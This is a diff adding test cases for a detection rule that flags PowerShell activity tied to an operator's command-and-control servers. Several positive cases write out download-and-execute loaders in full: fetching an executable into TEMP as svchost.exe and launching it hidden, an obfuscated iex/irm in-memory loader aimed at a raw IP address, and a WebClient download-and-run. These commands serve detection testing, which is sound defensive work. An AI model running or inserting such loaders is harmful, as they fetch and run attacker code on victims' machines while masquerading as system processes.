@@ -1,0 +1,52 @@
+rule: tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-powershell.yml
+cases:
+  - name: win.ps1 content (iwr from an R2 signed URL, hidden --bypass launch)
+    expect: true
+    event:
+      ScriptBlockText: |-
+        $B1="https://example-account.r2.cloudflarestorage.com/nm-mirrors/agent-windows.exe?X-Amz-Algorithm=AWS4-HMAC-SHA256"
+        $T="$env:TEMP\svchost.exe"
+        try { iwr -UseBasicParsing -TimeoutSec 150 $B1 -OutFile $T } catch { certutil -urlcache -split -f $B1 $T }
+        if ((Test-Path $T) -and (Get-Item $T).Length -gt 100000) { Start-Process -FilePath $T -ArgumentList "--bypass" -WindowStyle Hidden }
+  - name: irm download from the public R2 bucket
+    expect: true
+    event:
+      ScriptBlockText: irm https://pub-9f713b44098e49fc88246a955a24dd58.r2.dev/bootstrap.txt
+  - name: Invoke-WebRequest from an r2.cloudflarestorage.com host
+    expect: true
+    event:
+      ScriptBlockText: Invoke-WebRequest -Uri https://acct.r2.cloudflarestorage.com/b/agent-windows.exe -OutFile $env:TEMP\a.exe
+  - name: in-memory loader that builds its URL with '-f[char]47
+    expect: true
+    event:
+      ScriptBlockText: iex(irm('http:{0}{0}149.104.111.71{0}x'-f[char]47))
+  - name: Net.WebClient DownloadFile writing tdx.exe
+    expect: true
+    event:
+      ScriptBlockText: $u='https://203.0.113.5/a';$t=$env:TEMP+'\tdx.exe';try{(New-Object Net.WebClient).DownloadFile($u,$t)}catch{};if(Test-Path $t){Start-Process $t '--bypass'}
+  - name: svchost.exe saved and started hidden with --bypass (URL not logged)
+    expect: true
+    event:
+      ScriptBlockText: |-
+        $T="$env:TEMP\svchost.exe"
+        Start-Process -FilePath $T -ArgumentList "--bypass" -WindowStyle Hidden
+  - name: administrator downloads a Microsoft installer with iwr
+    expect: false
+    event:
+      ScriptBlockText: iwr https://download.microsoft.com/download/x/setup.exe -OutFile C:\Temp\setup.exe
+  - name: R2 host mentioned without a fetch command
+    expect: false
+    event:
+      ScriptBlockText: Write-Host "Bucket host is acct.r2.cloudflarestorage.com"
+  - name: Net.WebClient DownloadFile writing an ordinary tool
+    expect: false
+    event:
+      ScriptBlockText: (New-Object Net.WebClient).DownloadFile('https://example.com/tool.zip', "$env:TEMP\tool.zip")
+  - name: ordinary format-operator string
+    expect: false
+    event:
+      ScriptBlockText: "'{0}/api/status' -f $base | Invoke-RestMethod"
+  - name: hidden launch of a different executable
+    expect: false
+    event:
+      ScriptBlockText: Start-Process -FilePath C:\Tools\runner.exe -ArgumentList "--verbose" -WindowStyle Hidden
